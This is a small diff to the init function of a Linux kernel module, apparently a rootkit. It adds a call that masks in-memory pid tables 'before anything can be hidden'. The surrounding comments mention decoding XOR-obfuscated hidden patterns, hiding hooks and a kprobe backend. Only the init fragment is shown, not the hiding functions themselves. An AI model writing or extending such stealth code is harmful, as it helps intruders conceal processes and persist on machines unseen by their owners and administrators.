@@ -196,6 +196,8 @@ static int __init nch_init(void)
 
     /* Decode XOR-obfuscated hidden patterns before any hiding hook. */
     nch_decode_patterns();
+    /* Mask the in-memory pid tables before anything can be hidden. */
+    nch_pid_mask_init();
 
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
     /* v8.6 (P5): pre-4.17 kprobe backend — resolve current_kprobe +
